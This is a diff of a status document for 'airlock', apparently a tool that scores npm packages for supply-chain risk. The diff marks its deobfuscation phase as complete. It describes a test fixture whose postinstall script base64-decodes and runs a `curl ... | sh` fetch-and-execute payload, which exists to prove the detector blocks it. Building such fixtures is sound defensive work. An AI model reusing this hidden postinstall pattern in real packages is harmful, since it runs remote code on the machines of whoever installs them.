@@ -87,19 +87,20 @@ PYTHONPATH=/Users/virajjadhav/airlock/backend python scratchpad/demo_agent.py
 - Scoring only reads a signal's `value` when `error is None and isinstance(value, dict)`. Otherwise it treats it as missing and degrades gracefully.
 - Stable signal names used by scoring: `registry_metadata`, `downloads`, `osv_advisories`, `typosquat`, `repo_metadata`, `scorecard`, `tarball`, `install_scripts`, `scan_contents`, and (Phase 2) `deobfuscate`.
 
-## Current state (2026-07-09, updated mid-Phase-2)
+## Current state (2026-07-09, Phase 2 complete)
 
 - **Phase 1 (agent brain) is DONE and committed on `main`.** The ReAct loop works with `FakeLLM` offline and `AnthropicLLM` when a key is set.
 - Behavioral chain is wired into the agent: `fetch_tarball -> install_scripts -> scan_contents` all run inside `investigate_agentic`. The deterministic `agent/loop.py` path does metadata only.
-- **Phase 2 is IN PROGRESS. Tasks 1-3 are done and committed on `main`. Task 4 is the only thing left.** Full plan: `docs/superpowers/plans/2026-07-09-airlock-phase2-deobfuscate.md`.
-- Test baseline: **121 passed** (`cd backend && uv run pytest -q`).
-- Git: branch `main`. Committed this session: the deobfuscate signal, its wiring (catalog + MANDATORY + hard rule), and `verdict.report`. One unstaged change remains: `M backend/uv.lock` (harmless).
+- **Phase 2 is DONE.** Tasks 1-4 are implemented and committed on `main`. Full plan: `docs/superpowers/plans/2026-07-09-airlock-phase2-deobfuscate.md`.
+- Task 4 commit: `0fb4cef Prove the zero-day catch end to end: obfuscated postinstall -> deterministic BLOCK`.
+- The fixture, end-to-end BLOCK assertion, and fully offline `scratchpad/demo_zeroday.py` are complete. This shell lacks `uv` and the project dependencies, so the full pytest suite and demo still need to be run in the configured development environment.
+- One unrelated unstaged change remains: `M backend/uv.lock` (harmless).
 
 ### Phase 2 progress detail
 - [x] Task 1 — `backend/signals/deobfuscate.py` + `tests/test_deobfuscate.py` (6 tests). Decodes base64 / `\xNN` hex escapes / plain hex / `String.fromCharCode`, bounded, printable-only, reports `reveals_remote_code` on the fetch+execute conjunction.
 - [x] Task 2 — wired into `agent/tools.py` (`TOOL_SCHEMAS`, `MANDATORY` after `fetch_tarball`, `run_tool` branch reading `context["package_root"]`) and a hard-block rule in `scoring/rules.py`. Tests added to `test_agent_tools.py` and `test_scoring.py`.
 - [x] Task 3 — `report: str = ""` on the `Verdict` dataclass; `investigate_agentic` captures the agent's last narration into `verdict.report` (explanation only, decision still `"rule"`). Test in `test_investigator.py`.
-- [ ] **Task 4 (DO THIS) — end-to-end zero-day catch.** Three pieces, all specified verbatim in the plan under "Task 4":
+- [x] **Task 4 — end-to-end zero-day catch.** Three pieces, all specified in the plan under "Task 4":
   1. `backend/tests/fixtures/build_malware.py` — `build_obfuscated_malware_tgz(name, version) -> bytes` that builds a package whose postinstall runs `node ./scripts/build.js`, where build.js base64-decodes `curl -s http://.../install.sh | sh` and `child_process.exec`s it. Add an empty `backend/tests/fixtures/__init__.py` so `tests.fixtures.build_malware` imports.
   2. `test_zero_day_obfuscated_package_is_blocked` in `test_investigator.py` — asserts `verdict.decision == "BLOCK"`, `decided_by == "rule"`, and a `deobfuscate` evidence row. Watch it FAIL first, then PASS (Tasks 1-3 already provide the behavior).
   3. `scratchpad/demo_zeroday.py` — the visible demo (FakeLLM, monkeypatch `signals.fetch_tarball.fetch` and `.download_capped` to serve the in-memory tarball). Run it with `PYTHONPATH=/Users/virajjadhav/airlock/backend python scratchpad/demo_zeroday.py` and confirm it prints the trace, the decoded payload, and a BLOCK.
